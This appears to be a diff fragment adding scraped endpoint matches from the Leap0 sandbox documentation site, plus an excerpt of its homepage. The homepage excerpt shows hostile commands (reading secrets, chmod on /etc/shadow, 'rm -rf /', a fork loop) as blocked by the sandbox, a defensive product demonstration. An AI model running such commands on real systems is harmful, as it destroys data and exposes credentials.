+        "snippet": "e persisted writable disk diff before the sandbox returns to `running`. \",icon:void 0,url:\"/api/sandbox/startSandbox\",$ref:\"(api)/api/sandbox/startSandbox.mdx\"},$R[124]={$id:\"(api)/api/sandbox/addSandboxMount.mdx\",type:\"page\",name:\"Add an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",d"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/addSandboxMount",
+        "snippet": "p\">POST\\x3C/span>\",description:\"Attach a new object storage mount to a running sandbox. Credentials remain on the runner and are not exposed inside the sandbox. \",icon:void 0,url:\"/api/sandbox/addSandboxMount\",$ref:\"(api)/api/sandbox/addSandboxMount.mdx\"},$R[125]={$id:\"(api)/api/sandbox/updateSandboxMount.mdx\",type:\"page\",name:\"Update an object storage mount\\x3C!-- --> \\x3Cspan class=\""
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/addSandboxMount",
+        "snippet": "new object storage mount to a running sandbox. Credentials remain on the runner and are not exposed inside the sandbox. \",icon:void 0,url:\"/api/sandbox/addSandboxMount\",$ref:\"(api)/api/sandbox/addSandboxMount.mdx\"},$R[125]={$id:\"(api)/api/sandbox/updateSandboxMount.mdx\",type:\"page\",name:\"Update an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-orange-600 dar"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/updateSandboxMount",
+        "snippet": "ials remain on the runner and are not exposed inside the sandbox. \",icon:void 0,url:\"/api/sandbox/addSandboxMount\",$ref:\"(api)/api/sandbox/addSandboxMount.mdx\"},$R[125]={$id:\"(api)/api/sandbox/updateSandboxMount.mdx\",type:\"page\",name:\"Update an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-orange-600 dark:text-orange-400 ms-auto text-xs text-nowrap\">PATCH\\x3C/"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/updateSandboxMount",
+        "snippet": ", `mount_path`, or `read_only` causes the mount to be remounted. Setting `prefix`, `access_key_id`, or `secret_access_key` to an empty string clears that value. \",icon:void 0,url:\"/api/sandbox/updateSandboxMount\",$ref:\"(api)/api/sandbox/updateSandboxMount.mdx\"},$R[126]={$id:\"(api)/api/sandbox/deleteSandboxMount.mdx\",type:\"page\",name:\"Delete an object storage mount\\x3C!-- --> \\x3Cspan clas"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/updateSandboxMount",
+        "snippet": "unt to be remounted. Setting `prefix`, `access_key_id`, or `secret_access_key` to an empty string clears that value. \",icon:void 0,url:\"/api/sandbox/updateSandboxMount\",$ref:\"(api)/api/sandbox/updateSandboxMount.mdx\"},$R[126]={$id:\"(api)/api/sandbox/deleteSandboxMount.mdx\",type:\"page\",name:\"Delete an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:t"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/deleteSandboxMount",
+        "snippet": "r `secret_access_key` to an empty string clears that value. \",icon:void 0,url:\"/api/sandbox/updateSandboxMount\",$ref:\"(api)/api/sandbox/updateSandboxMount.mdx\"},$R[126]={$id:\"(api)/api/sandbox/deleteSandboxMount.mdx\",type:\"page\",name:\"Delete an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:text-red-400 ms-auto text-xs text-nowrap\">DELETE\\x3C/span>"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/deleteSandboxMount",
+        "snippet": "medium text-red-600 dark:text-red-400 ms-auto text-xs text-nowrap\">DELETE\\x3C/span>\",description:\"Detach an existing object storage mount from a running sandbox.\",icon:void 0,url:\"/api/sandbox/deleteSandboxMount\",$ref:\"(api)/api/sandbox/deleteSandboxMount.mdx\"},$R[127]={$id:\"(api)/api/sandbox/getSandboxUserHomeDir.mdx\",type:\"page\",name:\"Get sandbox user home directory\\x3C!-- --> \\x3Cspan"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/deleteSandboxMount",
+        "snippet": "o text-xs text-nowrap\">DELETE\\x3C/span>\",description:\"Detach an existing object storage mount from a running sandbox.\",icon:void 0,url:\"/api/sandbox/deleteSandboxMount\",$ref:\"(api)/api/sandbox/deleteSandboxMount.mdx\"},$R[127]={$id:\"(api)/api/sandbox/getSandboxUserHomeDir.mdx\",type:\"page\",name:\"Get sandbox user home directory\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/getSandboxUserHomeDir",
+        "snippet": "ach an existing object storage mount from a running sandbox.\",icon:void 0,url:\"/api/sandbox/deleteSandboxMount\",$ref:\"(api)/api/sandbox/deleteSandboxMount.mdx\"},$R[127]={$id:\"(api)/api/sandbox/getSandboxUserHomeDir.mdx\",type:\"page\",name:\"Get sandbox user home directory\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/spa"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/getSandboxUserHomeDir",
+        "snippet": "font-medium text-green-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",description:\"Returns the resolved home directory for the sandbox user.\",icon:void 0,url:\"/api/sandbox/getSandboxUserHomeDir\",$ref:\"(api)/api/sandbox/getSandboxUserHomeDir.mdx\"},$R[128]={$id:\"(api)/api/sandbox/getSandboxWorkdir.mdx\",type:\"page\",name:\"Get sandbox workdir\\x3C!-- --> \\x3Cspan class=\"font-m"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/getSandboxUserHomeDir",
+        "snippet": "ms-auto text-xs text-nowrap\">GET\\x3C/span>\",description:\"Returns the resolved home directory for the sandbox user.\",icon:void 0,url:\"/api/sandbox/getSandboxUserHomeDir\",$ref:\"(api)/api/sandbox/getSandboxUserHomeDir.mdx\"},$R[128]={$id:\"(api)/api/sandbox/getSandboxWorkdir.mdx\",type:\"page\",name:\"Get sandbox workdir\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/getSandboxWorkdir",
+        "snippet": "urns the resolved home directory for the sandbox user.\",icon:void 0,url:\"/api/sandbox/getSandboxUserHomeDir\",$ref:\"(api)/api/sandbox/getSandboxUserHomeDir.mdx\"},$R[128]={$id:\"(api)/api/sandbox/getSandboxWorkdir.mdx\",type:\"page\",name:\"Get sandbox workdir\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",descript"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/getSandboxWorkdir",
+        "snippet": "reen-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",description:\"Returns the configured working directory used for the sandbox init command.\",icon:void 0,url:\"/api/sandbox/getSandboxWorkdir\",$ref:\"(api)/api/sandbox/getSandboxWorkdir.mdx\"},$R[129]={$id:\"(api)/api/sandbox/restoreSnapshot.mdx\",type:\"page\",name:\"Restore a snapshot\\x3C!-- --> \\x3Cspan class=\"font-mono fon"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/getSandboxWorkdir",
+        "snippet": "s text-nowrap\">GET\\x3C/span>\",description:\"Returns the configured working directory used for the sandbox init command.\",icon:void 0,url:\"/api/sandbox/getSandboxWorkdir\",$ref:\"(api)/api/sandbox/getSandboxWorkdir.mdx\"},$R[129]={$id:\"(api)/api/sandbox/restoreSnapshot.mdx\",type:\"page\",name:\"Restore a snapshot\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 m"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/restoreSnapshot",
+        "snippet": "onfigured working directory used for the sandbox init command.\",icon:void 0,url:\"/api/sandbox/getSandboxWorkdir\",$ref:\"(api)/api/sandbox/getSandboxWorkdir.mdx\"},$R[129]={$id:\"(api)/api/sandbox/restoreSnapshot.mdx\",type:\"page\",name:\"Restore a snapshot\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",descriptio"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/restoreSnapshot",
+        "snippet": "ored sandbox reuses the snapshot's template, CPU, memory, and disk settings. `timeout` auto-pause behavior and network policy can be overridden at restore time. \",icon:void 0,url:\"/api/sandbox/restoreSnapshot\",$ref:\"(api)/api/sandbox/restoreSnapshot.mdx\"},$R[130]={$id:\"(api)/api/sandbox/listSandboxes.mdx\",type:\"page\",name:\"List sandboxes\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/restoreSnapshot",
+        "snippet": "te, CPU, memory, and disk settings. `timeout` auto-pause behavior and network policy can be overridden at restore time. \",icon:void 0,url:\"/api/sandbox/restoreSnapshot\",$ref:\"(api)/api/sandbox/restoreSnapshot.mdx\"},$R[130]={$id:\"(api)/api/sandbox/listSandboxes.mdx\",type:\"page\",name:\"List sandboxes\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-au"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/listSandboxes",
+        "snippet": "se behavior and network policy can be overridden at restore time. \",icon:void 0,url:\"/api/sandbox/restoreSnapshot\",$ref:\"(api)/api/sandbox/restoreSnapshot.mdx\"},$R[130]={$id:\"(api)/api/sandbox/listSandboxes.mdx\",type:\"page\",name:\"List sandboxes\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",description:\""
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/listSandboxes",
+        "snippet": "p\">GET\\x3C/span>\",description:\"List sandboxes for the authenticated organization. Results can be filtered by state and sorted by creation time or current state. \",icon:void 0,url:\"/api/sandbox/listSandboxes\",$ref:\"(api)/api/sandbox/listSandboxes.mdx\"},$R[131]={$id:\"_14\",type:\"separator\",icon:void 0,name:\"Presigned URL\"},$R[132]={$id:\"(api)/api/presigned-url/createPresignedURL.mdx\",ty"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/listSandboxes",
+        "snippet": "dboxes for the authenticated organization. Results can be filtered by state and sorted by creation time or current state. \",icon:void 0,url:\"/api/sandbox/listSandboxes\",$ref:\"(api)/api/sandbox/listSandboxes.mdx\"},$R[131]={$id:\"_14\",type:\"separator\",icon:void 0,name:\"Presigned URL\"},$R[132]={$id:\"(api)/api/presigned-url/createPresignedURL.mdx\",type:\"page\",name:\"Create a presigned URL\\"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/presigned-url/createPresignedURL",
+        "snippet": "\",icon:void 0,url:\"/api/sandbox/listSandboxes\",$ref:\"(api)/api/sandbox/listSandboxes.mdx\"},$R[131]={$id:\"_14\",type:\"separator\",icon:void 0,name:\"Presigned URL\"},$R[132]={$id:\"(api)/api/presigned-url/createPresignedURL.mdx\",type:\"page\",name:\"Create a presigned URL\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",descri"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/presigned-url/createPresignedURL",
+        "snippet": "SHA-256 hash. The URL resolves to `https://\\x3Ctoken>.leap0.app` in production, or the matching environment-specific presigned domain in non-production stacks. \",icon:void 0,url:\"/api/presigned-url/createPresignedURL\",$ref:\"(api)/api/presigned-url/createPresignedURL.mdx\"},$R[133]={$id:\"(api)/api/presigned-url/deletePresignedURL.mdx\",type:\"page\",name:\"Delete a presigned URL\\x3C!-- --> \\x3Cspan"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/presigned-url/createPresignedURL",
+        "snippet": "ken>.leap0.app` in production, or the matching environment-specific presigned domain in non-production stacks. \",icon:void 0,url:\"/api/presigned-url/createPresignedURL\",$ref:\"(api)/api/presigned-url/createPresignedURL.mdx\"},$R[133]={$id:\"(api)/api/presigned-url/deletePresignedURL.mdx\",type:\"page\",name:\"Delete a presigned URL\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:tex"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/presigned-url/deletePresignedURL",
+        "snippet": "ific presigned domain in non-production stacks. \",icon:void 0,url:\"/api/presigned-url/createPresignedURL\",$ref:\"(api)/api/presigned-url/createPresignedURL.mdx\"},$R[133]={$id:\"(api)/api/presigned-url/deletePresignedURL.mdx\",type:\"page\",name:\"Delete a presigned URL\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:text-red-400 ms-auto text-xs text-nowrap\">DELETE\\x3C/span>\",descri"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/presigned-url/deletePresignedURL",
+        "snippet": "no font-medium text-red-600 dark:text-red-400 ms-auto text-xs text-nowrap\">DELETE\\x3C/span>\",description:\"Revoke a previously issued presigned URL for a sandbox.\",icon:void 0,url:\"/api/presigned-url/deletePresignedURL\",$ref:\"(api)/api/presigned-url/deletePresignedURL.mdx\"},$R[134]={$id:\"_15\",type:\"separator\",icon:void 0,name:\"Snapshot\"},$R[135]={$id:\"(api)/api/snapshot/createSnapshot.mdx\",type:"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/presigned-url/deletePresignedURL",
+        "snippet": "uto text-xs text-nowrap\">DELETE\\x3C/span>\",description:\"Revoke a previously issued presigned URL for a sandbox.\",icon:void 0,url:\"/api/presigned-url/deletePresignedURL\",$ref:\"(api)/api/presigned-url/deletePresignedURL.mdx\"},$R[134]={$id:\"_15\",type:\"separator\",icon:void 0,name:\"Snapshot\"},$R[135]={$id:\"(api)/api/snapshot/createSnapshot.mdx\",type:\"page\",name:\"Create a snapshot\\x3C!-- --> \\x3Cspan"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/snapshot/createSnapshot",
+        "snippet": ":\"/api/presigned-url/deletePresignedURL\",$ref:\"(api)/api/presigned-url/deletePresignedURL.mdx\"},$R[134]={$id:\"_15\",type:\"separator\",icon:void 0,name:\"Snapshot\"},$R[135]={$id:\"(api)/api/snapshot/createSnapshot.mdx\",type:\"page\",name:\"Create a snapshot\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/snapshot/createSnapshot",
+        "snippet": "ory image, VM state, writable disk diff, and resource configuration. The source sandbox resumes after the snapshot is stored unless `kill_sandbox_after` is set. \",icon:void 0,url:\"/api/snapshot/createSnapshot\",$ref:\"(api)/api/snapshot/createSnapshot.mdx\"},$R[136]={$id:\"(api)/api/snapshot/deleteSnapshot.mdx\",type:\"page\",name:\"Delete a snapshot\\x3C!-- --> \\x3Cspan class=\"font-mono font-m"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/snapshot/createSnapshot",
+        "snippet": "and resource configuration. The source sandbox resumes after the snapshot is stored unless `kill_sandbox_after` is set. \",icon:void 0,url:\"/api/snapshot/createSnapshot\",$ref:\"(api)/api/snapshot/createSnapshot.mdx\"},$R[136]={$id:\"(api)/api/snapshot/deleteSnapshot.mdx\",type:\"page\",name:\"Delete a snapshot\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:text-red-400 ms-a"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/snapshot/deleteSnapshot",
+        "snippet": "after the snapshot is stored unless `kill_sandbox_after` is set. \",icon:void 0,url:\"/api/snapshot/createSnapshot\",$ref:\"(api)/api/snapshot/createSnapshot.mdx\"},$R[136]={$id:\"(api)/api/snapshot/deleteSnapshot.mdx\",type:\"page\",name:\"Delete a snapshot\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:text-red-400 ms-auto text-xs text-nowrap\">DELETE\\x3C/span>\",description"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/snapshot/deleteSnapshot",
+        "snippet": "text-nowrap\">DELETE\\x3C/span>\",description:\"Delete a stored snapshot and its artifacts. Deletion fails if the snapshot is still referenced by an active sandbox. \",icon:void 0,url:\"/api/snapshot/deleteSnapshot\",$ref:\"(api)/api/snapshot/deleteSnapshot.mdx\"},$R[137]={$id:\"(api)/api/snapshot/listSnapshots.mdx\",type:\"page\",name:\"List snapshots\\x3C!-- --> \\x3Cspan class=\"font-mono font-mediu"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/snapshot/deleteSnapshot",
+        "snippet": "n:\"Delete a stored snapshot and its artifacts. Deletion fails if the snapshot is still referenced by an active sandbox. \",icon:void 0,url:\"/api/snapshot/deleteSnapshot\",$ref:\"(api)/api/snapshot/deleteSnapshot.mdx\"},$R[137]={$id:\"(api)/api/snapshot/listSnapshots.mdx\",type:\"page\",name:\"List snapshots\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-a"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/snapshot/listSnapshots",
+        "snippet": "n fails if the snapshot is still referenced by an active sandbox. \",icon:void 0,url:\"/api/snapshot/deleteSnapshot\",$ref:\"(api)/api/snapshot/deleteSnapshot.mdx\"},$R[137]={$id:\"(api)/api/snapshot/listSnapshots.mdx\",type:\"page\",name:\"List snapshots\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",description:\""
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/snapshot/listSnapshots",
+        "snippet": "\\x3C/span>\",description:\"List snapshots for the authenticated organization. Results can be filtered by snapshot name and sorted by creation time or template ID. \",icon:void 0,url:\"/api/snapshot/listSnapshots\",$ref:\"(api)/api/snapshot/listSnapshots.mdx\"},$R[138]={$id:\"_16\",type:\"separator\",icon:void 0,name:\"Template\"},$R[139]={$id:\"(api)/api/template/uploadTemplate.mdx\",type:\"page\",nam"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/snapshot/listSnapshots",
+        "snippet": "for the authenticated organization. Results can be filtered by snapshot name and sorted by creation time or template ID. \",icon:void 0,url:\"/api/snapshot/listSnapshots\",$ref:\"(api)/api/snapshot/listSnapshots.mdx\"},$R[138]={$id:\"_16\",type:\"separator\",icon:void 0,name:\"Template\"},$R[139]={$id:\"(api)/api/template/uploadTemplate.mdx\",type:\"page\",name:\"Upload a template\\x3C!-- --> \\x3Cspan"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/template/uploadTemplate",
+        "snippet": "D. \",icon:void 0,url:\"/api/snapshot/listSnapshots\",$ref:\"(api)/api/snapshot/listSnapshots.mdx\"},$R[138]={$id:\"_16\",type:\"separator\",icon:void 0,name:\"Template\"},$R[139]={$id:\"(api)/api/template/uploadTemplate.mdx\",type:\"page\",name:\"Upload a template\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/template/uploadTemplate",
+        "snippet": "template. The image is pulled, converted to a rootfs, and stored for later use when creating sandboxes. A maximum of 25 templates per organization is enforced. \",icon:void 0,url:\"/api/template/uploadTemplate\",$ref:\"(api)/api/template/uploadTemplate.mdx\"},$R[140]={$id:\"(api)/api/template/renameTemplate.mdx\",type:\"page\",name:\"Rename a template\\x3C!-- --> \\x3Cspan class=\"font-mono font-m"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/template/uploadTemplate",
+        "snippet": "to a rootfs, and stored for later use when creating sandboxes. A maximum of 25 templates per organization is enforced. \",icon:void 0,url:\"/api/template/uploadTemplate\",$ref:\"(api)/api/template/uploadTemplate.mdx\"},$R[140]={$id:\"(api)/api/template/renameTemplate.mdx\",type:\"page\",name:\"Rename a template\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-orange-600 dark:text-orange-40"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/template/renameTemplate",
+        "snippet": "andboxes. A maximum of 25 templates per organization is enforced. \",icon:void 0,url:\"/api/template/uploadTemplate\",$ref:\"(api)/api/template/uploadTemplate.mdx\"},$R[140]={$id:\"(api)/api/template/renameTemplate.mdx\",type:\"page\",name:\"Rename a template\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-orange-600 dark:text-orange-400 ms-auto text-xs text-nowrap\">PATCH\\x3C/span>\",descri"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "/api/search",
+        "snippet": "rationWarning:!0,children:[(0,j.jsx)(`head`,{children:(0,j.jsx)(rr,{})}),(0,j.jsxs)(`body`,{className:`flex flex-col min-h-screen`,children:[(0,j.jsxs)(Cr,{search:{options:{api:x(`/api/search`)}},children:[(0,j.jsx)(wr,{}),(0,j.jsx)(Wn,{})]}),(0,j.jsx)(ir,{})]})]})}var jr=Ue.update({id:`/$`,path:`/$`,getParentRoute:()=>kr}),Mr={IndexRoute:We.update({id:`/`,path:`/`,get"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "/api/index",
+        "snippet": "ed.set(e,t),t},getComponent(e){return c(e)},useContent(e,t){return(0,L.jsx)(c(e),{...t})}}}var bs=_s(),xs=Object.fromEntries(Object.entries(Object.assign({\"../../content/docs/(api)/api/index.mdx\":()=>x(()=>import(`./api-BI76D2N4.js`),__vite__mapDeps([0,1,2,3,4,5])),\"../../content/docs/(api)/code-interpreter/api/index.mdx\":()=>x(()=>import(`./api-DmuSpZZA.js`),__vite__"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "/api/index",
+        "snippet": "ect.entries(Object.assign({\"../../content/docs/(api)/api/index.mdx\":()=>x(()=>import(`./api-BI76D2N4.js`),__vite__mapDeps([0,1,2,3,4,5])),\"../../content/docs/(api)/code-interpreter/api/index.mdx\":()=>x(()=>import(`./api-DmuSpZZA.js`),__vite__mapDeps([6,1,2,3,4,5])),\"../../content/docs/(api)/desktop/api/index.mdx\":()=>x(()=>import(`./api-0bDAEqrT.js`),__vite__mapDeps(["
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "/api/index",
+        "snippet": "ps([0,1,2,3,4,5])),\"../../content/docs/(api)/code-interpreter/api/index.mdx\":()=>x(()=>import(`./api-DmuSpZZA.js`),__vite__mapDeps([6,1,2,3,4,5])),\"../../content/docs/(api)/desktop/api/index.mdx\":()=>x(()=>import(`./api-0bDAEqrT.js`),__vite__mapDeps([7,1,2,3,4,5])),\"../../content/docs/(api)/metadata-service/api/index.mdx\":()=>x(()=>import(`./api-C3eQO18x.js`),__vite__"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "/api/index",
+        "snippet": "ps([6,1,2,3,4,5])),\"../../content/docs/(api)/desktop/api/index.mdx\":()=>x(()=>import(`./api-0bDAEqrT.js`),__vite__mapDeps([7,1,2,3,4,5])),\"../../content/docs/(api)/metadata-service/api/index.mdx\":()=>x(()=>import(`./api-C3eQO18x.js`),__vite__mapDeps([8,1,2,3,4])),\"../../content/docs/(core)/account-management/api-keys.mdx\":()=>x(()=>import(`./api-keys-XGeMKygS.js`),__v"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "/api/web_experiments/",
+        "snippet": "ments&&!n)return e([]);var r=this._instance.get_property(`$web_experiments`);if(r&&!t)return e(r);this._instance._send_request({url:this._instance.requestRouter.endpointFor(`api`,`/api/web_experiments/?token=`+this.Rt.token),method:`GET`,callback:t=>e(t.statusCode===200&&t.json&&t.json.experiments||[])})}Bn(t,n,r){var i=r.filter((e=>e.id===t));i&&i.length>0&&(e.On(`Previewing we"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "/api/early_access_features/",
+        "snippet": "void 0&&(t=!1);var r=this.Wn(pu),i=n?`&`+n.map((e=>`stage=`+e)).join(`&`):``;if(r&&!t)return e(r);this._instance._send_request({url:this._instance.requestRouter.endpointFor(`api`,`/api/early_access_features/?token=`+this.Rt.token+i),method:`GET`,callback:t=>{var n,r;if(t.json){var i=t.json.earlyAccessFeatures;return(n=this.Xi)==null||n.unregister(pu),(r=this.Xi)==null||r.register({[pu"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "/api/product_tours/",
+        "snippet": "o)||t){var n=this.Xi;if(n){var r=n.props[Am];if(U(r)&&!t)return this.do=r,void e(r,{isLoaded:!0})}this._instance._send_request({url:this._instance.requestRouter.endpointFor(`api`,`/api/product_tours/?token=`+this._instance.config.token),method:`GET`,callback:t=>{var r=t.statusCode;if(r!==200||!t.json){var i=`Product Tours API could not be loaded, status: `+r;km.error(i),e([],{"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "/api/surveys/",
+        "snippet": "ar{surveys:n,context:r}=t;return e(n,r)})):(typeof Promise<`u`&&(this.ko=new Promise((e=>{n=e}))),this._instance._send_request({url:this._instance.requestRouter.endpointFor(`api`,`/api/surveys/?token=`+this.Rt.token),method:`GET`,timeout:this.Rt.surveys_request_timeout_ms,callback:t=>{var r;this.ko=null;var i=t.statusCode;if(i!==200||!t.json){var a=`Surveys API could not"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "/v1/logs",
+        "snippet": "turn{resourceLogs:[{resource:{attributes:ch(t)},scopeLogs:[{scope:{name:Ks.LIB_NAME},logRecords:e}]}]}}(t.map((e=>e.record)),r),a=this._instance.requestRouter.endpointFor(`api`,`/i/v1/logs`)+`?token=`+encodeURIComponent(this._instance.config.token);this._instance.Pr({method:`POST`,url:a,data:i,compression:`best-available`,batchKey:`logs`,transport:e})}}Yo(){this.Ni|"
+      },
+      {
+        "source_file": "chunks/docs_assets_env-DWm91jNs.js",
+        "match": "https://api.dev-01.leap0.dev",
+        "snippet": "n(e,t,n,r)});function vi(e,t={}){return Fn(_i,e,t)}function yi(e){return In(e)}var bi=`https://github.com/leap0-dev`,xi=n({clientPrefix:`LEAP0_`,client:{LEAP0_API_URL:$().default(`https://api.dev-01.leap0.dev`),LEAP0_SANDBOX_DOMAIN:X().min(1).default(`sandbox.dev-01.leap0.dev`),LEAP0_PRESIGNED_DOMAIN:X().min(1).default(`dev-01.leap0.app`),LEAP0_APP_URL:$().default(`https://app.leap0.de"
+      },
+      {
+        "source_file": "chunks/docs_assets_env-DWm91jNs.js",
+        "match": "https://api.leap0.dev",
+        "snippet": "OSTHOG_KEY:X().min(1).optional(),LEAP0_POSTHOG_HOST:$().default(`https://us.i.posthog.com`),LEAP0_POSTHOG_UI_HOST:$().default(`https://us.posthog.com`)},runtimeEnv:{LEAP0_API_URL:`https://api.leap0.dev`,LEAP0_SANDBOX_DOMAIN:`sandbox.leap0.dev`,LEAP0_PRESIGNED_DOMAIN:`leap0.app`,LEAP0_APP_URL:`https://app.leap0.dev/login`,LEAP0_CONTACT_EMAIL:`steven.passynkov@leap0.dev`,LEAP0_POS"
+      }
+    ]
+  },
+  "plain_text_excerpt": [
+    {
+      "url": "https://leap0.dev/",
+      "text": "Leap0 - The safest way to run untrusted code Leap0 - The safest way to run untrusted code Leap0 Docs Blog Sign In The safest way to run untrusted code Give every agent its own machine. Spin up in 100ms, run code, tear down. Get API Key Copy Prompt pip install leap0 1 from leap0 import Leap0Client 2 3 client = Leap0Client () 4 sandbox = client.sandboxes. create () 5 6 try : 7 result = sandbox.process. execute ( 8 command= \"echo Hello from Leap0\" , 9 cwd= \"/home/user\" , 10 timeout= 30 , 11 ) 12 print (result.exit_code) 13 print (result.stdout) 14 print (result.stderr) 15 finally : 16 sandbox. delete () 1 import Leap0Client from \"leap0\" 2 3 const client = new Leap0Client () 4 const sandbox = await client.sandboxes. create () 5 6 try { 7 const result = await sandbox.process. execute ({ 8 command : \"echo Hello from Leap0\" , 9 cwd : \"/home/user\" , 10 timeout : 30 , 11 }) 12 console. log (result.exitCode) 13 console. log (result.stdout) 14 console. log (result.stderr) 15 } finally { 16 await sandbox. delete () 17 await client. close () 18 } Avoid unintended access to your environment variables, databases, and other secure environments Protect against potentially unsafe system commands, unintended resource usage, and escalated privileges Lock down network egress with domain allowlists. Block data exfiltration and reverse shells. Leap0 Sandbox # Credential Isolation: ✓ Enforced $ printenv | grep -i secret ✗ No matching environment variables $ psql $DATABASE_URL ✗ Error: Connection refused $ aws sts get-caller-identity ✗ Error: Unable to locate credentials $ cat /run/secrets/db_password ✗ Error: No such file or directory # System Command Isolation: ✓ Active $ sudo chmod 777 /etc/shadow ✗ sandbox-user is not in the sudoers file $ rm -rf / --no-preserve-root ✗ Error: Filesystem access restricted $ mount /dev/sda1 /mnt ✗ Error: Host devices not accessible $ while true ; do fork; done ✗ Error: Resource limits exceeded 